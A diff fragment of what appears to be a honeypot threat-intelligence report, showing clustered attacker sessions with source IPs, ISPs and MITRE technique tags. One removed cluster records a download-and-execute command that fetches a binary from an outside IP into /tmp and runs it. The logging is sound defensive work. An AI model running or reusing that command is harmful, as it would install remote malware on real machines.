       ],
       "members": [
         {
-          "session_id": "IR-16d8f547cf67",
-          "src_ip": "35.210.145.127",
+          "session_id": "IR-babb0d0a3764",
+          "src_ip": "35.210.42.29",
           "country": "BE",
           "isp": "Google LLC",
           "command_count": 1,
-          "timestamp": "2026-12-18T05:28:19.829988Z"
-        }
-      ]
-    },
-    {
-      "cluster_id": "CLU-018",
-      "is_campaign": false,
-      "campaign_name": null,
-      "campaign_severity": null,
-      "campaign_description": null,
-      "matched_campaigns": [],
-      "session_count": 2,
-      "unique_ips": [
-        "106.13.95.100",
-        "110.232.113.173"
-      ],
-      "unique_ip_count": 2,
-      "sequence_hash": "6fa4c8ac58e7a1d9",
-      "ttps": [
-        {
-          "id": "T1082",
-          "name": "System Information Discovery"
-        }
-      ],
-      "representative_commands": [
-        "uname -s -m"
-      ],
-      "members": [
-        {
-          "session_id": "IR-0bf2d1701dba",
-          "src_ip": "110.232.113.173",
-          "country": "AU",
-          "isp": "Mammoth Media Pty Ltd",
-          "command_count": 1,
-          "timestamp": "2026-12-18T08:56:53.699433Z"
-        },
-        {
-          "session_id": "IR-71feffdb77c2",
-          "src_ip": "106.13.95.100",
-          "country": "CN",
-          "isp": "Beijing Baidu Netcom Science and Technology Co., Ltd.",
-          "command_count": 1,
-          "timestamp": "2026-12-18T15:40:25.042531Z"
-        }
-      ]
-    },
-    {
-      "cluster_id": "CLU-019",
-      "is_campaign": false,
-      "campaign_name": null,
-      "campaign_severity": null,
-      "campaign_description": null,
-      "matched_campaigns": [],
-      "session_count": 6,
-      "unique_ips": [
-        "196.251.102.210"
-      ],
-      "unique_ip_count": 1,
-      "sequence_hash": "f19d22e46dd9e8a6",
-      "ttps": [
-        {
-          "id": "T1105",
-          "name": "Ingress Tool Transfer"
-        },
-        {
-          "id": "T1140",
-          "name": "Deobfuscate/Decode Files"
-        }
-      ],
-      "representative_commands": [
-        "cd /tmp ; curl -O http://196.251.102.210/8844 ; chmod 777 8844 ; ./8844"
-      ],
-      "members": [
-        {
-          "session_id": "IR-11598913a1e9",
-          "src_ip": "196.251.102.210",
-          "country": "DE",
-          "isp": "Secure Internet Limited",
-          "command_count": 1,
-          "timestamp": "2026-12-18T12:06:36.791014Z"
-        }
-      ]
-    },
-    {
-      "cluster_id": "CLU-020",
-      "is_campaign": false,
-      "campaign_name": null,
-      "campaign_severity": null,
-      "campaign_description": null,
-      "matched_campaigns": [],
-      "session_count": 500,
-      "unique_ips": [
-        "77.239.124.219"
-      ],
-      "unique_ip_count": 1,
-      "sequence_hash": "7ab552f01de999cb",
-      "ttps": [
-        {
-          "id": "T1082",
-          "name": "System Information Discovery"
-        }
-      ],
-      "representative_commands": [
-        "uname -s -v -n -r -m"
-      ],
-      "members": [
-        {
-          "session_id": "IR-222300e31068",
-          "src_ip": "77.239.124.219",
-          "country": "NL",
-          "isp": "ROCKET & MARINICA LTD",
-          "command_count": 1,
-          "timestamp": "2026-12-18T12:49:34.727998Z"
-        }
-      ]
-    },
-    {
-      "cluster_id": "CLU-021",
-      "is_campaign": false,
-      "campaign_name": null,
-      "campaign_severity": null,
-      "campaign_description": null,
-      "matched_campaigns": [],
-      "session_count": 1,
-      "unique_ips": [
-        "196.251.102.78"
-      ],
-      "unique_ip_count": 1,
-      "sequence_hash": "dfe17b04a5b2e47f",
-      "ttps": [],
-      "representative_commands": [
-        "echo QZ7X"
-      ],
-      "members": [
-        {
-          "session_id": "IR-20a760d81a86",
-          "src_ip": "196.251.102.78",
-          "country": "DE",
-          "isp": "Secure Internet Limited",
-          "command_count": 1,
-          "timestamp": "2026-12-18T14:46:14.709679Z"
+          "timestamp": "2026-12-19T02:47:24.349265Z"
         }
       ]
     }
